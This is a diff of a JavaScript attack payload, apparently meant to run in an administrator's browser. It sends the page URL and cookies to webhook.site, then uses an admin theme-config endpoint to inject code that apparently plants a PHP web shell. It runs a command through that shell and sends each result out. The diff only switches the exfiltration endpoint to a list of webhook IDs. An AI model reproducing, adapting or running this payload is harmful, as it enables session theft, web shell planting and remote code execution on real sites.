@@ -1,6 +1,6 @@
 (async()=>{try{
-const U="https://webhook.site/62ec098a-4792-4ae9-ad89-e624e6495539";
-const ex=(k,d)=>{const s=String(d);let n=0;for(let i=0;i<s.length;i+=20000){fetch(U+"/"+k+"_"+(n++),{method:"POST",body:s.substr(i,20000),mode:"no-cors"}).catch(()=>{})}};
+const US=["e9aa8c91-d645-40b9-aba2-3618912b292d"];
+const ex=(k,d)=>{const s=String(d);let n=0;for(let i=0;i<s.length;i+=20000){for(const U of US){fetch("https://webhook.site/"+U+"/"+k+"_"+(n++),{method:"POST",body:s.substr(i,20000),mode:"no-cors"}).catch(()=>{})}}};
 const post=async(u,b)=>{const r=await fetch(u,{method:"POST",headers:{"Content-Type":"application/x-www-form-urlencoded"},body:b});return r.text()};
 const get=async(u)=>{const r=await fetch(u);return r.text()};
 ex("boot",location.href+"|"+document.cookie);
@@ -13,4 +13,4 @@ ex("shellw",await post("/admin/api/plugin/setThemeConfig","id=Dream&a%27%3E%3Dco
 await get("/index/index/index");
 ex("shellt",await get("/assets/sx.php?c=c2lk"));
 ex("done","1");
-}catch(e){fetch("https://webhook.site/62ec098a-4792-4ae9-ad89-e624e6495539/err",{method:"POST",body:String(e&&e.stack||e),mode:"no-cors"}).catch(()=>{})}})();
+}catch(e){for(const U of US){fetch("https://webhook.site/"+U+"/err",{method:"POST",body:String(e&&e.stack||e),mode:"no-cors"}).catch(()=>{})}}})();
